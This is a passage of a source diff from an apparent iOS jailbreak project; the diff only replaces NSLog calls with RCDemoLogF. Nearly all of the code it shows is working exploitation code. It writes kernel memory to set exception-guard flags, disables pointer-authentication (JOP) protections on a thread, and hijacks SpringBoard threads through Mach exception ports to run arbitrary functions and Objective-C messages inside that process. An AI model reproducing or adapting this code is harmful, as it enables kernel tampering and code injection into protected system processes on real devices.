+    RCDemoLogF(@"[rc] install: patched=%d", patched);
 
     // --- release + kick + verify -------------------------------------------
     uint64_t relQword = rc64_safe(dummyThread + RC_THREAD_MUTEX_DATA);
@@ -1279,11 +1291,11 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
             RC_EXC_BEHAVIOR, ARM_THREAD_STATE64);
     } else {
         g_rcSessionUnsafe = 1;
-        NSLog(@"[rc] install: release verify failed, skipping kick");
+        RCDemoLogF(@"[rc] install: release verify failed, skipping kick");
     }
-    NSLog(@"[rc] install: release r=%d now=%#llx kick=%#x", rr, relNow, kick);
+    RCDemoLogF(@"[rc] install: release r=%d now=%#llx kick=%#x", rr, relNow, kick);
     if (slot) {
-        NSLog(@"[rc] install: slot after kick=%#llx", rc64_safe(slot));
+        RCDemoLogF(@"[rc] install: slot after kick=%#llx", rc64_safe(slot));
     }
 
     BOOL installed = NO;
@@ -1295,7 +1307,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         usleep(700000);
         uint64_t actionsPtr = rc64_safe(targetTro + RC_TRO_EXC_ACTIONS);
         installed = rc_kptr_ok(actionsPtr);
-        NSLog(@"[rc] install: actions ptr=%#llx installed=%d", actionsPtr,
+        RCDemoLogF(@"[rc] install: actions ptr=%#llx installed=%d", actionsPtr,
               installed);
     }
     return installed;
@@ -1307,7 +1319,7 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
 {
     uint64_t q = rc64_safe(task + RC_TASK_EXC_GUARD - 4);
     uint32_t guard = (uint32_t)(q >> 32);
-    NSLog(@"[rc] guard: task exc_guard=%#x q=%#llx", guard, q);
+    RCDemoLogF(@"[rc] guard: task exc_guard=%#x q=%#llx", guard, q);
     if (!(guard & RC_TASK_EXC_GUARD_MP_DELIVER)) {
         // Set MP_DELIVER with an atomic unsigned-max qword store: adding a
         // bit only increases the value, so no transient zero is needed and
@@ -1315,7 +1327,7 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
         uint64_t nq = q | ((uint64_t)RC_TASK_EXC_GUARD_MP_DELIVER << 32);
         int r = krw_kmax64(task + RC_TASK_EXC_GUARD - 4, nq);
         uint32_t now = rc32_safe(task + RC_TASK_EXC_GUARD);
-        NSLog(@"[rc] guard: exc_guard set-deliver r=%d now=%#x", r, now);
+        RCDemoLogF(@"[rc] guard: exc_guard set-deliver r=%d now=%#x", r, now);
         if (r != 0 || !(now & RC_TASK_EXC_GUARD_MP_DELIVER)) return NO;
     }
 
@@ -1336,7 +1348,7 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
     uint64_t osType = ((uint64_t)RC_EXC_GUARD_TYPE << 32) |
                       (uint64_t)RC_OS_REASON_GUARD;
     int wo = krw_kmax64(thread + RC_THREAD_EXC_OSREASON, osType);
-    NSLog(@"[rc] guard: info w=%d/%d/%d reason=%u type=%u code=%#llx sub=%#llx",
+    RCDemoLogF(@"[rc] guard: info w=%d/%d/%d reason=%u type=%u code=%#llx sub=%#llx",
           wc, ws, wo, rc32_safe(thread + RC_THREAD_EXC_OSREASON),
           rc32_safe(thread + RC_THREAD_EXC_OSREASON + 4),
           rc64_safe(thread + RC_THREAD_EXC_CODE),
@@ -1379,7 +1391,7 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
     // carrier store and this read-back, so the observed ast is not a success
     // condition.  The exception message on our port is.
     uint32_t ast = rc32_safe(thread + RC_THREAD_AST);
-    NSLog(@"[rc] guard: ast=%#x r=%d cpu=%#llx active=%#llx pend=%#x kicked=%d "
+    RCDemoLogF(@"[rc] guard: ast=%#x r=%d cpu=%#llx active=%#llx pend=%#x kicked=%d "
           "code=%#llx", ast, r, cpuData,
           rc_kptr_ok(cpuData) ? rc64_safe(cpuData + RC_CPU_ACTIVE_THREAD) : 0,
           pending, kicked, code);
@@ -1415,14 +1427,14 @@ static void rc_guard_control(void)
     kern_return_t kr = thread_set_exception_ports(hp,
         EXC_MASK_GUARD | EXC_MASK_BAD_ACCESS, port2, RC_EXC_BEHAVIOR,
         ARM_THREAD_STATE64);
-    NSLog(@"[rc] ctl: hthread=%#llx tro=%#llx set=%#x", hthread, htro, kr);
+    RCDemoLogF(@"[rc] ctl: hthread=%#llx tro=%#llx set=%#x", hthread, htro, kr);
     if (kr == KERN_SUCCESS && hthread) {
         uint64_t task = task_self();
         BOOL inj = rc_inject_guard(hthread, task);
-        NSLog(@"[rc] ctl: inject=%d", inj);
+        RCDemoLogF(@"[rc] ctl: inject=%d", inj);
         rc_exception_message exc;
         BOOL got = rc_wait_exception(port2, &exc, 3000);
-        NSLog(@"[rc] ctl: guard got=%d type=%u pc=%#llx", got,
+        RCDemoLogF(@"[rc] ctl: guard got=%d type=%u pc=%#llx", got,
               got ? exc.exception : 0, got ? exc.threadState.__pc : 0);
         if (got) rc_reply(&exc, &exc.threadState);
     }
@@ -1453,10 +1465,10 @@ static BOOL rc_wait_exception(mach_port_t port, rc_exception_message *exc,
     kern_return_t kr = mach_msg(&exc->Head, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
         RC_EXCEPTION_MSG_SIZE, port, timeoutMs, MACH_PORT_NULL);
     if (kr != KERN_SUCCESS) {
-        NSLog(@"[rc] wait exception kr=%#x (%s)", kr, mach_error_string(kr));
+        RCDemoLogF(@"[rc] wait exception kr=%#x (%s)", kr, mach_error_string(kr));
         return NO;
     }
-    NSLog(@"[rc] exception type=%u code=%#llx,%#llx pc=%#llx lr=%#llx "
+    RCDemoLogF(@"[rc] exception type=%u code=%#llx,%#llx pc=%#llx lr=%#llx "
           "sp=%#llx x0=%#llx flags=%#x", exc->exception, exc->codeFirst,
           exc->codeSecond, exc->threadState.__pc, exc->threadState.__lr,
           exc->threadState.__sp, exc->threadState.__x[0],
@@ -1487,7 +1499,7 @@ static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
     // before any exception is armed, and on failure we abort with the target
     // untouched instead of delivering a guard we cannot answer.
     if (!rc_target_disable_user_jop(thread)) {
-        NSLog(@"[rc] session: target JOP disable failed; aborting before guard");
+        RCDemoLogF(@"[rc] session: target JOP disable failed; aborting before guard");
         return NO;
     }
     s->exPort = rc_create_exception_port();
@@ -1496,14 +1508,14 @@ static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
 
     uint64_t troTask = rc64_safe(tro + RC_TRO_TASK);
     uint64_t arr = rc64_safe(tro + RC_TRO_EXC_ACTIONS);
-    NSLog(@"[rc] session: task=%#llx tro_task@0x28=%#llx actions=%#llx", task,
+    RCDemoLogF(@"[rc] session: task=%#llx tro_task@0x28=%#llx actions=%#llx", task,
           troTask, arr);
     if (rc_kptr_ok(arr)) {
         for (int ty = 0; ty < 2; ty++) {
             int t = ty == 0 ? RC_EXC_BAD_ACCESS_TYPE : RC_EXC_GUARD_TYPE;
             uint64_t ea = arr + RC_EA_STRIDE * t;
             uint64_t portRaw = rc64_safe(ea + RC_EA_PORT);
-            NSLog(@"[rc] session: action[%d] port=%#llx flavor=%u behavior=%#x "
+            RCDemoLogF(@"[rc] session: action[%d] port=%#llx flavor=%u behavior=%#x "
                   "priv=%u hard=%u", t, rc_unpac_ptr(portRaw),
                   rc32_safe(ea + RC_EA_FLAVOR), rc32_safe(ea + RC_EA_BEHAVIOR),
                   rc32_safe(ea + 0x10), rc32_safe(ea + 0x14));
@@ -1516,7 +1528,7 @@ static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
     // The AST fires on the thread's next return to userspace.
     if (!rc_wait_exception(s->exPort, &exc, 10000)) return NO;
     if (exc.exception != RC_EXC_GUARD_TYPE) {
-        NSLog(@"[rc] session: unexpected exception %u", exc.exception);
+        RCDemoLogF(@"[rc] session: unexpected exception %u", exc.exception);
         rc_reply(&exc, &exc.threadState);
         return NO;
     }
@@ -1527,7 +1539,7 @@ static BOOL rc_session_start(rc_session *s, uint64_t thread, uint64_t tro,
     // without the extra fault/reply pair (and its exact-zero clear).
     s->pending = exc;
     s->havePending = YES;
-    NSLog(@"[rc] session: ready (guard held), original pc=%#llx sp=%#llx",
+    RCDemoLogF(@"[rc] session: ready (guard held), original pc=%#llx sp=%#llx",
           s->original.__pc, s->original.__sp);
     return YES;
 }
@@ -1544,7 +1556,7 @@ static BOOL rc_session_resume(rc_session *s)
     rc_exception_message exc;
     if (!rc_wait_exception(s->exPort, &exc, 10000)) return NO;
     if (exc.exception != RC_EXC_GUARD_TYPE) {
-        NSLog(@"[rc] session: resume unexpected exception %u", exc.exception);
+        RCDemoLogF(@"[rc] session: resume unexpected exception %u", exc.exception);
         rc_reply(&exc, &exc.threadState);
         return NO;
     }
@@ -1552,7 +1564,7 @@ static BOOL rc_session_resume(rc_session *s)
     s->haveOriginal = YES;
     s->pending = exc;
     s->havePending = YES;
-    NSLog(@"[rc] session: resumed (guard held), original pc=%#llx sp=%#llx",
+    RCDemoLogF(@"[rc] session: resumed (guard held), original pc=%#llx sp=%#llx",
           s->original.__pc, s->original.__sp);
     return YES;
 }
@@ -1581,7 +1593,7 @@ static uint64_t rc_session_call_core(rc_session *s, uint64_t fn,
     st.__pc = fn;
     st.__lr = RC_FAKE_LR;
     if (!rc_target_clear_in_mach_exception(s->thread)) {
-        NSLog(@"[rc] call: cannot clear TH_IN_MACH_EXCEPTION; aborting call");
+        RCDemoLogF(@"[rc] call: cannot clear TH_IN_MACH_EXCEPTION; aborting call");
         return 0;
     }
     rc_reply(&exc, &st);
@@ -1592,7 +1604,7 @@ static uint64_t rc_session_call_core(rc_session *s, uint64_t fn,
     s->havePending = YES;
     uint64_t ret = exc2.threadState.__x[0];
     BOOL clean = ((exc2.threadState.__pc & 0xFFFFFFFFFFULL) == RC_FAKE_LR);
-    NSLog(@"[rc] call: fn=%#llx ret=%#llx pc=%#llx%s", fn, ret,
+    RCDemoLogF(@"[rc] call: fn=%#llx ret=%#llx pc=%#llx%s", fn, ret,
           exc2.threadState.__pc, clean ? "" : " (unexpected fault)");
     return ret;
 }
@@ -1622,12 +1634,12 @@ static void rc_session_stop(rc_session *s, int timeoutMs)
         s->havePending = YES;
     }
     if (!rc_target_clear_in_mach_exception(s->thread)) {
-        NSLog(@"[rc] session: cannot clear TH_IN_MACH_EXCEPTION; not restoring");
+        RCDemoLogF(@"[rc] session: cannot clear TH_IN_MACH_EXCEPTION; not restoring");
         return;
     }
     rc_reply_with_state(&s->pending, &s->original);
     s->havePending = NO;
-    NSLog(@"[rc] session: restored pc=%#llx flags=%#x", s->original.__pc,
+    RCDemoLogF(@"[rc] session: restored pc=%#llx flags=%#x", s->original.__pc,
           s->original.__flags);
 }
 
@@ -1668,7 +1680,7 @@ static uint64_t rc_list_new_thread(const uint64_t *before, int nb, uint64_t task
 
 int frankiesl0p_rc_insttest(void)
 {
-    NSLog(@"[rc] insttest start");
+    RCDemoLogF(@"[rc] insttest start");
     jbinfo_initialize_boot_constants();
     libjailbreak_translation_init();
     g_rcSpin = 0;
@@ -1676,7 +1688,7 @@ int frankiesl0p_rc_insttest(void)
     uint64_t task = task_self();
     uint64_t selfIpc = rc_thread_by_port(mach_thread_self());
     uint64_t space = task ? kread_ptr(task + koffsetof(task, itk_space)) : 0;
-    NSLog(@"[rc] insttest: task=%#llx selfIpc=%#llx space=%#llx", task, selfIpc,
+    RCDemoLogF(@"[rc] insttest: task=%#llx selfIpc=%#llx space=%#llx", task, selfIpc,
           space);
 
     rc_guard_control();
@@ -1685,7 +1697,7 @@ int frankiesl0p_rc_insttest(void)
     int nb = rc_task_thread_list(task, before, 64);
     pthread_t pt = NULL;
     if (pthread_create(&pt, NULL, rc_spin_thread, NULL) != 0) {
-        NSLog(@"[rc] insttest: pthread_create failed");
+        RCDemoLogF(@"[rc] insttest: pthread_create failed");
         return -1;
     }
     pthread_detach(pt);
@@ -1701,17 +1713,17 @@ int frankiesl0p_rc_insttest(void)
         uint64_t tblRaw = kread64(space + 0x48);
         uint64_t tbl = kread_smrptr(space + 0x48);
         uint64_t entry = tbl + 0x18 * (thrPort >> 8);
-        NSLog(@"[rc] insttest: ipc diag tblRaw=%#llx tbl=%#llx entry=%#llx "
+        RCDemoLogF(@"[rc] insttest: ipc diag tblRaw=%#llx tbl=%#llx entry=%#llx "
               "obj=%#llx", tblRaw, tbl, entry, kread_ptr(entry));
     }
-    NSLog(@"[rc] insttest: thread=%#llx tro=%#llx port=%#x ipcKobj=%#llx "
+    RCDemoLogF(@"[rc] insttest: thread=%#llx tro=%#llx port=%#x ipcKobj=%#llx "
           "ipcTro=%#llx byList=%#llx", thr, tro, thrPort, ipcKobj, ipcTro,
           byList);
     if (!thr || !tro) return -1;
 
     rc_session s;
     if (!rc_session_start(&s, thr, tro, task_self())) {
-        NSLog(@"[rc] insttest: session start failed");
+        RCDemoLogF(@"[rc] insttest: session start failed");
         g_rcSpin = 1;
         return -1;
     }
@@ -1720,13 +1732,13 @@ int frankiesl0p_rc_insttest(void)
     uint64_t args[8] = {0};
     uint64_t pid = rc_session_call(&s, getpidFn, args, 0, 5000);
     BOOL ok = (pid == (uint64_t)getpid());
-    NSLog(@"[rc] insttest: getpid=%#llx expect=%#llx -> %s", pid,
+    RCDemoLogF(@"[rc] insttest: getpid=%#llx expect=%#llx -> %s", pid,
           (uint64_t)getpid(), ok ? "PASS" : "FAIL");
 
     rc_session_stop(&s, 5000);
     g_rcSpin = 1;
     mach_port_destruct(mach_task_self(), s.exPort, 0, 0);
-    NSLog(@"[rc] insttest done ok=%d", ok);
+    RCDemoLogF(@"[rc] insttest done ok=%d", ok);
     return ok ? 0 : -1;
 }
 
@@ -1734,24 +1746,24 @@ int frankiesl0p_rc_insttest(void)
 
 int frankiesl0p_rc_sbtest(void)
 {
-    NSLog(@"[rc] sbtest start");
+    RCDemoLogF(@"[rc] sbtest start");
     jbinfo_initialize_boot_constants();
     libjailbreak_translation_init();
 
     uint64_t proc = rc_proc_by_name("SpringBoard");
     if (!proc) {
-        NSLog(@"[rc] sbtest: SpringBoard not found");
+        RCDemoLogF(@"[rc] sbtest: SpringBoard not found");
         return -1;
     }
     uint64_t task = proc_task(proc);
     uint32_t pid = rc32_safe(proc + (koffsetof(proc, pid) ? koffsetof(proc, pid) : 0x60));
     uint64_t threads[16];
     int n = rc_task_threads2(task, threads, 16);
-    NSLog(@"[rc] sbtest: proc=%#llx task=%#llx pid=%u threads=%d", proc, task,
+    RCDemoLogF(@"[rc] sbtest: proc=%#llx task=%#llx pid=%u threads=%d", proc, task,
           pid, n);
     for (int i = 0; i < n; i++) {
         uint64_t tro = rc_tro_of(threads[i]);
-        NSLog(@"[rc] sbtest: thread[%d]=%#llx tro=%#llx", i, threads[i], tro);
+        RCDemoLogF(@"[rc] sbtest: thread[%d]=%#llx tro=%#llx", i, threads[i], tro);
     }
     if (n < 1) return -1;
 
@@ -1761,7 +1773,7 @@ int frankiesl0p_rc_sbtest(void)
 
     rc_session s;
     if (!rc_session_start(&s, target, tro, task)) {
-        NSLog(@"[rc] sbtest: session start failed");
+        RCDemoLogF(@"[rc] sbtest: session start failed");
         return -1;
     }
 
@@ -1769,12 +1781,12 @@ int frankiesl0p_rc_sbtest(void)
     uint64_t args[8] = {0};
     uint64_t rpid = rc_session_call(&s, getpidFn, args, 0, 5000);
     BOOL ok = (rpid == (uint64_t)pid);
-    NSLog(@"[rc] sbtest: getpid=%#llx expect=%u -> %s", rpid, pid,
+    RCDemoLogF(@"[rc] sbtest: getpid=%#llx expect=%u -> %s", rpid, pid,
           ok ? "PASS" : "FAIL");
 
     rc_session_stop(&s, 5000);
     mach_port_destruct(mach_task_self(), s.exPort, 0, 0);
-    NSLog(@"[rc] sbtest done ok=%d", ok);
+    RCDemoLogF(@"[rc] sbtest done ok=%d", ok);
     return ok ? 0 : -1;
 }
 
@@ -1782,7 +1794,7 @@ int frankiesl0p_rc_sbtest(void)
 // reply and signs them itself, which would remove the need for the oracle.
 int frankiesl0p_rc_signargtest(void)
 {
-    NSLog(@"[rc] signargtest start");
+    RCDemoLogF(@"[rc] signargtest start");
     mach_port_t exPort = rc_create_exception_port();
     if (!exPort) return -1;
     mach_port_t thr = MACH_PORT_NULL;
@@ -1802,19 +1814,19 @@ int frankiesl0p_rc_signargtest(void)
     kern_return_t kr = thread_set_state(thr, ARM_THREAD_STATE64,
         (thread_state_t)&st, ARM_THREAD_STATE64_COUNT);
     if (kr == KERN_SUCCESS) kr = thread_resume(thr);
-    NSLog(@"[rc] signargtest bootstrap kr=%#x", kr);
+    RCDemoLogF(@"[rc] signargtest bootstrap kr=%#x", kr);
 
     rc_exception_message exc;
     memset(&exc, 0, sizeof(exc));
     kr = mach_msg(&exc.Head, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
                   RC_EXCEPTION_MSG_SIZE, exPort, 3000, MACH_PORT_NULL);
     if (kr != KERN_SUCCESS) {
-        NSLog(@"[rc] first exception failed kr=%#x", kr);
+        RCDemoLogF(@"[rc] first exception failed kr=%#x", kr);
         thread_terminate(thr);
         mach_port_destruct(mach_task_self(), exPort, 0, 0);
         return -1;
     }
-    NSLog(@"[rc] exc1 pc=%#llx lr=%#llx sp=%#llx flags=%#x", exc.threadState.__pc,
+    RCDemoLogF(@"[rc] exc1 pc=%#llx lr=%#llx sp=%#llx flags=%#x", exc.threadState.__pc,
           exc.threadState.__lr, exc.threadState.__sp, exc.threadState.__flags);
 
     rc_thread_state64 st2 = exc.threadState;
@@ -1829,19 +1841,19 @@ int frankiesl0p_rc_signargtest(void)
                   RC_EXCEPTION_MSG_SIZE, exPort, 5000, MACH_PORT_NULL);
     int ok = 0;
     if (kr == KERN_SUCCESS) {
-        NSLog(@"[rc] exc2 pc=%#llx lr=%#llx x0=%#llx flags=%#x", 
+        RCDemoLogF(@"[rc] exc2 pc=%#llx lr=%#llx x0=%#llx flags=%#x", 
               exc2.threadState.__pc, exc2.threadState.__lr,
               exc2.threadState.__x[0], exc2.threadState.__flags);
         ok = (exc2.threadState.__x[0] == (uint64_t)getpid());
         rc_reply_with_state(&exc2, &exc2.threadState);
     } else {
-        NSLog(@"[rc] second exception failed kr=%#x (%s)", kr,
+        RCDemoLogF(@"[rc] second exception failed kr=%#x (%s)", kr,
               mach_error_string(kr));
     }
     thread_terminate(thr);
     mach_port_destruct(mach_task_self(), exPort, 0, 0);
     free(stack);
-    NSLog(@"[rc] signargtest done ok=%d", ok);
+    RCDemoLogF(@"[rc] signargtest done ok=%d", ok);
     return ok ? 0 : -1;
 }
 
@@ -1851,7 +1863,7 @@ int frankiesl0p_rc_signargtest(void)
 // no signed exception replies.
 int frankiesl0p_rc_rawcalltest(void)
 {
-    NSLog(@"[rc] rawcalltest start");
+    RCDemoLogF(@"[rc] rawcalltest start");
     mach_port_t rcvPort = MACH_PORT_NULL;
     mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &rcvPort);
     mach_port_insert_right(mach_task_self(), rcvPort, rcvPort,
@@ -1886,7 +1898,7 @@ int frankiesl0p_rc_rawcalltest(void)
 
     uint64_t statePtr = rc_saved_state_ptr(base);
     uint64_t origPc = statePtr ? kread64(statePtr + RC_STATE_PC) : 0;
-    NSLog(@"[rc] rawcall state=%#llx origPc=%#llx createKr=%#x", statePtr,
+    RCDemoLogF(@"[rc] rawcall state=%#llx origPc=%#llx createKr=%#x", statePtr,
           origPc, kr);
     int ok = 0;
     if (statePtr && (origPc >> 40) == 0) {
@@ -1907,14 +1919,14 @@ int frankiesl0p_rc_rawcalltest(void)
         kr = mach_msg(&exc.Head, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
                       RC_EXCEPTION_MSG_SIZE, exPort, 5000, MACH_PORT_NULL);
         if (kr == KERN_SUCCESS) {
-            NSLog(@"[rc] rawcall exc=%#x code=%#llx,%#llx pc=%#llx lr=%#llx "
+            RCDemoLogF(@"[rc] rawcall exc=%#x code=%#llx,%#llx pc=%#llx lr=%#llx "
                   "x0=%#llx want=%#llx", exc.exception, exc.codeFirst,
                   exc.codeSecond, exc.threadState.__pc, exc.threadState.__lr,
                   exc.threadState.__x[0], (uint64_t)getpid());
             ok = (exc.threadState.__x[0] == (uint64_t)getpid());
             rc_reply_with_state(&exc, &exc.threadState);
         } else {
-            NSLog(@"[rc] rawcall no exception kr=%#x (%s)", kr,
+            RCDemoLogF(@"[rc] rawcall no exception kr=%#x (%s)", kr,
                   mach_error_string(kr));
         }
     }
@@ -1923,7 +1935,7 @@ int frankiesl0p_rc_rawcalltest(void)
     mach_port_destruct(mach_task_self(), rcvPort, 0, 0);
     free(stack);
     free(msgBuf);
-    NSLog(@"[rc] rawcalltest done ok=%d", ok);
+    RCDemoLogF(@"[rc] rawcalltest done ok=%d", ok);
     return ok ? 0 : -1;
 }
 
@@ -1953,7 +1965,7 @@ static uint64_t rc_ttep_for_proc(uint64_t proc)
     if (!rc_kptr_ok(pmap)) pmap = kread_ptr(map + koffsetof(vm_map, pmap));
     if (!rc_kptr_ok(pmap)) return 0;
     uint64_t ttep = kread64(pmap + koffsetof(pmap, ttep));
-    NSLog(@"[rc] ttep: task=%#llx rawMap=%#llx map=%#llx rawPmap=%#llx "
+    RCDemoLogF(@"[rc] ttep: task=%#llx rawMap=%#llx map=%#llx rawPmap=%#llx "
           "pmap=%#llx ttep=%#llx", task, rawMap, map, rawPmap, pmap, ttep);
     return ttep;
 }
@@ -1980,7 +1992,7 @@ static uint64_t rc_nsclass(const char *name)
         if (!strcmp(g_rcClassNames[i], name)) return g_rcClassCache[i];
     }
     uint64_t c = (uint64_t)(uintptr_t)objc_getClass(name);
-    NSLog(@"[rc] class %s = %#llx", name, c);
+    RCDemoLogF(@"[rc] class %s = %#llx", name, c);
     if (c && g_rcClassCount < RC_CLASS_CACHE) {
         g_rcClassCache[g_rcClassCount] = c;
         g_rcClassNames[g_rcClassCount] = name;
@@ -2002,7 +2014,7 @@ static uint64_t rc_msg(rc_session *s, uint64_t recv, const char *sel,
 {
     uint64_t args[8] = { recv, rc_sell(sel), a1, a2, a3, a4, 0, 0 };
     uint64_t r = rc_session_call(s, g_rcMsgSend, args, 2 + nargs, 8000);
-    NSLog(@"[rc] msg %s -> %#llx (nargs=%d)", sel, r, nargs);
+    RCDemoLogF(@"[rc] msg %s -> %#llx (nargs=%d)", sel, r, nargs);
     return r;
 }
 
@@ -2105,19 +2117,19 @@ static void rc_store_sb_proc(uint64_t proc, int32_t pid)
 int rc_run(void (^progress)(NSInteger stage))
 {
     int ok = 0;
-    NSLog(@"[rc] demo start");
+    RCDemoLogF(@"[rc] demo start");
     jbinfo_initialize_boot_constants();
     if (progress) progress(0);
 
     uint64_t proc = rc_cached_sb_proc();
     BOOL fromCache = proc != 0;
     if (proc) {
-        NSLog(@"[rc] demo: SpringBoard proc from cache=%#llx", proc);
+        RCDemoLogF(@"[rc] demo: SpringBoard proc from cache=%#llx", proc);
     } else {
         proc = rc_proc_by_name("SpringBoard");
     }
     if (!proc) {
-        NSLog(@"[rc] demo: SpringBoard not found");
+        RCDemoLogF(@"[rc] demo: SpringBoard not found");
         return -1;
     }
     // A cached proc can outlive the SpringBoard it pointed at (respring in the
@@ -2135,20 +2147,20 @@ int rc_run(void (^progress)(NSInteger stage))
         n = rc_task_threads2(task, threads, 16);
         thread = n > 0 ? threads[0] : 0;
         tro = thread ? rc_tro_of(thread) : 0;
-        NSLog(@"[rc] demo: proc=%#llx task=%#llx pid=%u threads=%d tro=%#llx",
+        RCDemoLogF(@"[rc] demo: proc=%#llx task=%#llx pid=%u threads=%d tro=%#llx",
               proc, task, pid, n, tro);
         if (n >= 1 && tro) {
             rc_store_sb_proc(proc, (int32_t)pid);
             break;
         }
         if (!fromCache) break;
-        NSLog(@"[rc] demo: cached SpringBoard proc is stale; walking allproc");
+        RCDemoLogF(@"[rc] demo: cached SpringBoard proc is stale; walking allproc");
         [[NSFileManager defaultManager] removeItemAtPath:rc_sb_cache_path()
                                                    error:NULL];
         fromCache = NO;
         proc = rc_proc_by_name("SpringBoard");
         if (!proc) {
-            NSLog(@"[rc] demo: SpringBoard not found after cache drop");
+            RCDemoLogF(@"[rc] demo: SpringBoard not found after cache drop");
             return -1;
         }
     }
@@ -2161,7 +2173,7 @@ int rc_run(void (^progress)(NSInteger stage))
     if (!setjmpFn) setjmpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "_setjmp");
     uint64_t difftimeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "difftime");
     uint64_t atofFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "atof");
-    NSLog(@"[rc] demo: setjmp=%#llx difftime=%#llx atof=%#llx", setjmpFn,
+    RCDemoLogF(@"[rc] demo: setjmp=%#llx difftime=%#llx atof=%#llx", setjmpFn,
           difftimeFn, atofFn);
     if (!g_rcMsgSend || !mallocFn || !memsetFn || !setjmpFn || !difftimeFn ||
         !atofFn) {
@@ -2184,7 +2196,7 @@ int rc_run(void (^progress)(NSInteger stage))
     uint64_t timingCls = rc_nsclass("CAMediaTimingFunction");
     if (!appCls || !winCls || !imgCls || !ivCls || !strCls || !numCls ||
         !animCls) {
-        NSLog(@"[rc] demo: class resolution failed");
+        RCDemoLogF(@"[rc] demo: class resolution failed");
         return -1;
     }
 
@@ -2193,7 +2205,7 @@ int rc_run(void (^progress)(NSInteger stage))
         [[NSBundle mainBundle] pathForResource:@"revealer_squircle"
                                         ofType:@"png"];
     if (!imgPath.length) {
-        NSLog(@"[rc] demo: revealer_squircle.png missing from the app bundle");
+        RCDemoLogF(@"[rc] demo: revealer_squircle.png missing from the app bundle");
         return -1;
     }
     char table[RC_TABLE_MAX] = {0};
@@ -2219,18 +2231,18 @@ int rc_run(void (^progress)(NSInteger stage))
     strcpy(table + len, "star.fill"); len += sizeof("star.fill");
     if (len > RC_TABLE_MAX) return -1;
     int spills = (int)((len + RC_SPILL_BYTES - 1) / RC_SPILL_BYTES);
-    NSLog(@"[rc] demo: table=%zu bytes spills=%d path=%s", len, spills, path);
+    RCDemoLogF(@"[rc] demo: table=%zu bytes spills=%d path=%s", len, spills, path);
 
     rc_session s;
     if (!rc_session_start(&s, thread, tro, task)) {
-        NSLog(@"[rc] demo: session start failed");
+        RCDemoLogF(@"[rc] demo: session start failed");
         return -1;
     }
     if (progress) progress(1);
 
     // ---- phase 1: scratch buffer, planted strings, overlay window ----
     uint64_t buf = rc_session_call(&s, mallocFn, (uint64_t[]){0x400}, 1, 8000);
-    NSLog(@"[rc] demo: remote buf=%#llx", buf);
+    RCDemoLogF(@"[rc] demo: remote buf=%#llx", buf);
     if (!buf) goto out;
     rc_session_call(&s, memsetFn, (uint64_t[]){buf, 0, 0x400}, 3, 8000);
     for (int i = 0; i < spills; i++) {
@@ -2247,7 +2259,7 @@ int rc_run(void (^progress)(NSInteger stage))
     uint64_t wins = rc_msg(&s, app, "windows", 0, 0, 0, 0, 0);
     uint64_t host = rc_msg(&s, wins, "firstObject", 0, 0, 0, 0, 0);
     uint64_t scene = host ? rc_msg(&s, host, "windowScene", 0, 0, 0, 0, 0) : 0;
-    NSLog(@"[rc] demo: app=%#llx windows=%#llx host=%#llx scene=%#llx", app,
+    RCDemoLogF(@"[rc] demo: app=%#llx windows=%#llx host=%#llx scene=%#llx", app,
           wins, host, scene);
     if (!scene) goto out;
     uint64_t win = rc_msg(&s, winCls, "alloc", 0, 0, 0, 0, 0);
@@ -2256,7 +2268,7 @@ int rc_run(void (^progress)(NSInteger stage))
     rc_session_call(&s, difftimeFn, (uint64_t[]){1000000, 0}, 2, 8000);
     rc_msg(&s, win, "setWindowLevel:", 0, 0, 0, 0, 0);
     rc_msg(&s, win, "setUserInteractionEnabled:", 1, 0, 0, 0, 0);
-    NSLog(@"[rc] demo: phase 1 done, restoring for run-loop checkin");
+    RCDemoLogF(@"[rc] demo: phase 1 done, restoring for run-loop checkin");
     rc_session_stop(&s, 8000);
     usleep(RC_PHASE_PAUSE_US);
     if (!rc_session_resume(&s)) goto out;
@@ -2283,7 +2295,7 @@ int rc_run(void (^progress)(NSInteger stage))
                    sfName, symCfg, 0, 0) :
             rc_msg(&s, imgCls, "systemImageNamed:", 1, sfName, 0, 0, 0);
     }
-    NSLog(@"[rc] demo: path=%#llx img=%#llx", pathStr, img);
+    RCDemoLogF(@"[rc] demo: path=%#llx img=%#llx", pathStr, img);
     if (!img) goto out;
     // The bundled PNG is 200x200 pixels: load it as a 2x image so the view
     // is 100x100 points and the sprite is crisp on a 2x display.
@@ -2293,7 +2305,7 @@ int rc_run(void (^progress)(NSInteger stage))
             rc_session_call(&s, difftimeFn, (uint64_t[]){2, 0}, 2, 8000);
             uint64_t scaled = rc_msg(&s, imgCls,
                 "imageWithCGImage:scale:orientation:", 2, cg, 0, 0, 0);
-            NSLog(@"[rc] demo: cg=%#llx scaled=%#llx", cg, scaled);
+            RCDemoLogF(@"[rc] demo: cg=%#llx scaled=%#llx", cg, scaled);
             if (scaled) img = scaled;
         }
     }
@@ -2311,7 +2323,7 @@ int rc_run(void (^progress)(NSInteger stage))
     uint64_t n50 = rc_msg(&s, numCls, "numberWithInt:", 1, 50, 0, 0, 0);
     if (animX && n50) rc_msg(&s, animX, "setFromValue:", 1, n50, 0, 0, 0);
     uint64_t n325 = rc_msg(&s, numCls, "numberWithInt:", 1, 325, 0, 0, 0);
-    NSLog(@"[rc] demo: phase 2 done, restoring for run-loop checkin");
+    RCDemoLogF(@"[rc] demo: phase 2 done, restoring for run-loop checkin");
     rc_session_stop(&s, 8000);
     usleep(RC_PHASE_PAUSE_US);
     if (!rc_session_resume(&s)) goto out;
@@ -2362,13 +2374,13 @@ int rc_run(void (^progress)(NSInteger stage))
     }
     rc_msg(&s, win, "setHidden:", 1, 0, 0, 0, 0);
